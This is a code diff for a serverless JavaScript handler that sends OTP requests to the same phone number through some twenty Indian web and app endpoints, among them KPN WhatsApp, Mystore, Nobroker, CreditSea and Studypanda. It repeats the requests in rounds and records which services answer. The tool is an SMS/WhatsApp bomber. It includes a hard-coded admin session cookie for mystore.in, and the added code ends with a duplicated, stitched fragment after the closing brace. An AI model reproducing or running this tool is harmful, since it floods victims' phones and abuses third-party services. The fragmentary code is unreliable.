@@ -8,7 +8,7 @@ const CORS = {
   "Access-Control-Allow-Headers": "Content-Type",
 };
 
-const BATCH_SIZE = 3;
+const BATCH_SIZE = 1;
 const BATCH_DELAY_MS = 1;
 
 function targets(num) {
@@ -18,10 +18,7 @@ function targets(num) {
   const a = (name, type, url, method, headers, body) => ({ name, type, url, method, headers, body });
 
   return [
-    // ---- WhatsApp ----
     a("KPN WhatsApp","WhatsApp","https://api.kpnfresh.com/s/authn/api/v1/otp-generate?channel=AND&version=3.2.6","POST",{"x-app-id":"66ef3594-1e51-4e15-87c5-05fc8208a20f","content-type":"application/json; charset=UTF-8"},J({"notification_channel":"WHATSAPP","phone_number":{"country_code":"+91","number":n}})),
-
-    // ---- SMS ----
     a("Mystore","SMS","https://www.mystore.in/api/1/entity/ms.users/_/sendOtp?new_otp_flow=1","PUT",{"accept":"application/json, text/plain, */*","accept-language":"en-US,en;q=0.9","content-type":"application/json","cookie":"admin_token=s%3AUuSDjqOpXlW9-td7LcMQ2WzEtJXUzyX5.CWnFt7ppApwQKQjWBUqVfKKCeUIjC8NNSbFWrKhsk3E","origin":"https://www.mystore.in","referer":"https://www.mystore.in/dashboard/","user-agent":"Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Mobile Safari/537.36"},J({"data":{"phone":`+91${n}`}})),
     a("Rs9-in","SMS","https://rs9-in.rs9uniors.com/services/user/auth/v1/sendCode","POST",{"accept":"application/json, text/plain, */*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"account":n,"deviceId":"7fa715d3f1e539ab3003071c1e5c089c","loginType":1,"phoneCountryCode":"+91","cfToken":""})),
     a("Nobroker","SMS","https://www.nobroker.in/api/v3/account/otp/send?isOTPMandatory=true","POST",{"accept":"application/json, text/plain, */*","accept-language":"en-US,en;q=0.9","content-type":"application/x-www-form-urlencoded"},`phone=${n}&countryCode=IN`),
@@ -32,8 +29,6 @@ function targets(num) {
     a("CreditSea","SMS","https://backend.creditsea.com/api/v1/otp/generate-otp","POST",{"accept":"application/json, text/plain, */*","accept-language":"en-US,en;q=0.9","content-type":"application/json","platform":"CREDITSEA"},J({"fName":null,"lName":null,"phoneNumber":n,"isWebUser":true})),
     a("IGP","SMS","https://www.igp.com/v2/loginSignup","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json; charset=UTF-8","x-requested-with":"XMLHttpRequest"},J({"email":"","mprefix":"91","mob":n,"cid":"99","claimNumber":false,"newUserFlag":false,"verifyOtp":false,"otp":"","isGuest":false,"isInternational":false})),
     a("Vidyagram","SMS",`https://vidyagram.studybeepro.site/auth.php?action=send_otp&mobile=${n}`,"GET",{"accept":"*/*","accept-language":"en-US,en;q=0.9"}),
-
-    // ---- StudyPanda ----
     a("Studypanda Vidyakul","SMS","https://studypanda.live/api/vidyakul/auth","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"action":"send_otp","mobile":n})),
     a("Studypanda Tarungrover","SMS","https://studypanda.live/api/tarungrover/auth","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"action":"send_otp","mode":"phone","mobile":n,"email":""})),
     a("Studypanda RWA","SMS",`https://studypanda.live/api/rwa/get/sendotp?phone=${n}&device_id=59ecd5fb-b744-4efd-bfb7-e35d4a375871`,"GET",{}),
@@ -59,24 +54,12 @@ function analyzeResponse(status, txt, ct) {
   const body = (txt || "").trim();
   const low = body.toLowerCase();
 
-  if (status < 200 || status >= 300) {
-    return { ok: false, reason: `HTTP ${status}` };
-  }
-  if (!body) {
-    return { ok: false, reason: "Empty body (2xx)" };
-  }
-  if ((ct || "").includes("text/html") && !/otp|success/i.test(low)) {
-    return { ok: false, reason: "HTML page (not API)" };
-  }
-  if (/"success"\s*:\s*false/i.test(body) || /"status"\s*:\s*false/i.test(body) || /"ok"\s*:\s*false/i.test(body)) {
-    return { ok: false, reason: "Soft fail (success:false)" };
-  }
-  if (/"(error|err|message)"\s*:\s*"/i.test(body) && /invalid|not valid|failed|error|denied|expired|missing|required/i.test(low)) {
-    return { ok: false, reason: "Soft fail (error message)" };
-  }
-  if (/^(invalid|error|failed|unauthorized|forbidden)/i.test(body)) {
-    return { ok: false, reason: "Soft fail (" + body.slice(0, 40) + ")" };
-  }
+  if (status < 200 || status >= 300) return { ok: false, reason: `HTTP ${status}` };
+  if (!body) return { ok: false, reason: "Empty body (2xx)" };
+  if ((ct || "").includes("text/html") && !/otp|success/i.test(low)) return { ok: false, reason: "HTML page (not API)" };
+  if (/"success"\s*:\s*false/i.test(body) || /"status"\s*:\s*false/i.test(body) || /"ok"\s*:\s*false/i.test(body)) return { ok: false, reason: "Soft fail (success:false)" };
+  if (/"(error|err|message)"\s*:\s*"/i.test(body) && /invalid|not valid|failed|error|denied|expired|missing|required/i.test(low)) return { ok: false, reason: "Soft fail (error message)" };
+  if (/^(invalid|error|failed|unauthorized|forbidden)/i.test(body)) return { ok: false, reason: "Soft fail (" + body.slice(0, 40) + ")" };
   return { ok: true };
 }
 
@@ -98,11 +81,7 @@ async function call(cfg) {
     throw e;
   }
 
-  return {
-    httpStatus: r.status,
-    durationMs: ms,
-    responseBody: txt.slice(0, 2000),
-  };
+  return { httpStatus: r.status, durationMs: ms, responseBody: txt.slice(0, 2000) };
 }
 
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
@@ -135,9 +114,92 @@ export const onRequest = async ({ request }) => {
       send({ event: "start", total: allApis.length, delay, rounds });
 
       const succeeded = new Map();
-      const failedFinal = [];
       let totalSent = 0;
       let totalFailed = 0;
+
+      for (let round = 1; round <= rounds; round++) {
+        send({ event: "round_start", round, total: rounds, attemptCount: allApis.length });
+        const roundFailed = [];
+
+        for (let i = 0; i < allApis.length; i += BATCH_SIZE) {
+          const batch = allApis.slice(i, i + BATCH_SIZE);
+
+          batch.forEach((cfg, j) => {
+            send({ event: "request_start", round, index: i + j + 1, total: allApis.length, api: cfg.name });
+          });
+
+          const settled = await Promise.allSettled(batch.map(call));
+
+          settled.forEach((o, j) => {
+            const cfg = batch[j];
+            const { base, endpoint } = splitUrl(cfg.url);
+
+            if (o.status === "fulfilled") {
+              totalSent++;
+              const entry = {
+                api: cfg.name, type: cfg.type, method: cfg.method,
+                base, endpoint, url: cfg.url,
+                httpStatus: o.value.httpStatus,
+                durationMs: o.value.durationMs,
+                response: o.value.responseBody,
+                round,
+              };
+              const key = cfg.name + "|" + cfg.url;
+              if (!succeeded.has(key)) succeeded.set(key, entry);
+              send({ event: "result", status: "success", ...entry });
+            } else {
+              totalFailed++;
+              const r = o.reason;
+              const isT = r?.name === "TimeoutError" || r?.name === "AbortError";
+              roundFailed.push(cfg);
+              send({
+                event: "result", status: "failed",
+                api: cfg.name, type: cfg.type, method: cfg.method,
+                base, endpoint, url: cfg.url,
+                httpStatus: r?.httpStatus ?? null,
+                error: isT ? `Timeout ${T}ms` : (r?.message || "Unknown"),
+                response: r?.responseBody || "",
+                round,
+              });
+            }
+          });
+
+          const isLastBatch = i + BATCH_SIZE >= allApis.length;
+          const isLastRound = round === rounds;
+          if (delay > 0 && !(isLastBatch && isLastRound)) {
+            send({ event: "gap", ms: delay, round });
+            await sleep(delay);
+          }
+        }
+
+        send({ event: "round_done", round, remaining: roundFailed.length });
+      }
+
+      send({
+        event: "done",
+        summary: {
+          total: allApis.length * rounds,
+          fulfilled: totalSent,
+          rejected: totalFailed,
+          rounds, delay,
+          totalDurationMs: Date.now() - t0,
+        },
+        succeededApis: Array.from(succeeded.values()),
+      });
+
+      controller.close();
+    },
+  });
+
+  return new Response(stream, {
+    headers: {
+      "Content-Type": "text/event-stream",
+      "Cache-Control": "no-cache",
+      "Connection": "keep-alive",
+      ...CORS,
+    },
+  });
+};      let totalFailed = 0;
 
       for (let round = 1; round <= rounds; round++) {
         send({ event: "round_start", round, total: rounds, attemptCount: allApis.length });
